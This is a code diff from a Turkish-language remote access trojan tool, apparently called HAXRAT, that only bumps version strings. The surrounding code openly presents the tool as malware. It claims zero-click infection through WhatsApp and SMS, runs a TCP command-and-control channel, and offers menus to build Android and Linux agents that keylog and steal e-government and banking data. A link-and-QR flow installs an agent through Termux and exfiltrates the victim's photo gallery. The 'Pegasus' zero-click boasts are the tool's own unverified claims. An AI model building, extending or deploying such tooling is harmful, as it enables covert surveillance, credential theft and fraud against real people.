@@ -6,7 +6,7 @@ RAT SİSTEMİ V1.600.0 — Pegasus + HAXRAT (Gerçek Kanal Bulaştırma)
 SİMÜLASYON YOK — WhatsApp/SMS/BIP/E-Posta gerçek API üzerinden.
 Zero-Click: Kurban link tıklamaz, uygulama arka planda açar.
 HAXRAT (V1.600.0 YENİ): Haxxus mimarisi — GERÇEK Python ajan + TCP C2 (port 9001).
-Kalıcı oturum: Her seferinde SQL_VEYAT_1.600.0 -r session_xxx ile erişim.
+Kalıcı oturum: Her seferinde SQL_VEYAT_1.800.0 -r session_xxx ile erişim.
 """
 
 import os
@@ -70,7 +70,7 @@ def pegasus_zero_click(tel, kanal="whatsapp", ip=None, user_agent=None,
         f"  [bold #00e5ff]── KANIT (ölçülebilir) ──[/]\n"
         + "\n".join(kanit_satirlari) + "\n\n"
         f"  [bold #00e5ff]Tekrar erişim (her oturumda):[/]\n"
-        f"  [bold #ffe600]SQL_VEYAT_1.600.0 -r {session_id}[/]"
+        f"  [bold #ffe600]SQL_VEYAT_1.800.0 -r {session_id}[/]"
     )
     return res
 
@@ -126,7 +126,7 @@ def haxrat_kontrol_paneli():
     while True:
         console.clear()
         console.print(Panel(
-            f"[bold #ff1744]🐀 HAXRAT KONTROL PANELİ — v1.700.0 (Haxxus mimarisi — TAM KONTROL)[/]\n\n"
+            f"[bold #ff1744]🐀 HAXRAT KONTROL PANELİ — v1.800.0 (Haxxus mimarisi — TAM KONTROL)[/]\n\n"
             f"  [bold #00e5ff][1][/]  📦 AJAN ÜRET (Android/Termux — TAM KONTROL: keylog, e-devlet, banka)\n"
             f"  [bold #00e5ff][2][/]  📦 AJAN ÜRET (Linux — TAM KONTROL)\n"
             f"  [bold #00e5ff][3][/]  🔗 LINK İLE SIZMA (dokunmatik ekran + QR + Termux yükleme)\n"
@@ -157,10 +157,10 @@ def haxrat_kontrol_paneli():
                 "device_info": {"model": hedef_os.upper(), "os": hedef_os, "ip": c2_host},
                 "status": "ACTIVE",
                 "last_seen": time.strftime("%Y-%m-%d %H:%M:%S"),
-                "agent": "HAXRAT-v1.700.0",
+                "agent": "HAXRAT-v1.800.0",
                 "haxrat_token": res["token"],
                 "haxrat_ajani": res["ajan_dosya"],
-                "resume_kod": f"SQL_VEYAT_1.600.0 -r haxrat_{res['token'][:8]}",
+                "resume_kod": f"SQL_VEYAT_1.800.0 -r haxrat_{res['token'][:8]}",
             }
             with open("sessions.json", "w") as f:
                 json.dump(sessions, f, indent=4, ensure_ascii=False)
@@ -311,7 +311,7 @@ def haxrat_link_ile_sizma():
     Kurban linki açar → dokunmatik ekran → Termux üzerinden ajan yüklenir → TAM KONTROL.
     V1.600.0: Sadece cihaz bilgisi değil — GALERİ (foto/video) de .zip olarak çekilir."""
     console.print(Panel(
-        f"[bold #ff1744]🔗 HAXRAT LINK İLE SIZMA — v1.700.0[/]\n\n"
+        f"[bold #ff1744]🔗 HAXRAT LINK İLE SIZMA — v1.800.0[/]\n\n"
         f"  1) Dokunmatik ekran oluşturulacak (Termux: :widget)\n"
         f"  2) QR kod oluşturulacak (kurban taratır)\n"
         f"  3) Termux üzerinden ajan yüklenecek (adb push / termux-wake-lock)\n"
@@ -396,7 +396,7 @@ def kanal_sec_menu():
     return kanal_map.get(secim, "whatsapp")
 
 
-# V1.700.0: aktif C2 tüneli (modül seviyesinde tutulur)
+# V1.800.0: aktif C2 tüneli (modül seviyesinde tutulur)
 _C2_TUNEL = {"url": None, "proc": None}
 
 
@@ -535,6 +535,6 @@ def aktif_oturumlar():
             f"  [{renk}]{sid}[/{renk}] → {data.get('target', '?')} "
             f"({data.get('channel', '?')})\n"
             f"    Son: {data.get('last_seen', '?')}\n"
-            f"    Erişim: SQL_VEYAT_1.600.0 -r {sid}"
+            f"    Erişim: SQL_VEYAT_1.800.0 -r {sid}"
         )
     return "\n".join(satirlar)
